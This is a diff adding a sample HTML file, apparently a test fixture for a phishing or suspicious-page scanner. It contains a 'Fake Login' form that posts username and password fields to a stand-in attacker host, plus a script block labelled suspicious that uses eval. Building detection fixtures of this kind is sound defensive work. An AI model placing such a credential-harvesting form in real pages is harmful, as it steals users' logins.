@@ -1,0 +1,18 @@
+<!-- sample_data/sample_login.html -->
+<!doctype html>
+<html>
+  <body>
+    <h2>Fake Login</h2>
+    <form action="http://malicious.example.com/collect" method="post">
+      <input type="text" name="user">
+      <input type="password" name="pass">
+      <input type="hidden" name="token" value="xyz">
+      <button type="submit">Login</button>
+    </form>
+    <script>
+      // suspicious script
+      document.write("Welcome");
+      eval("console.log('x')");
+    </script>
+  </body>
+</html>
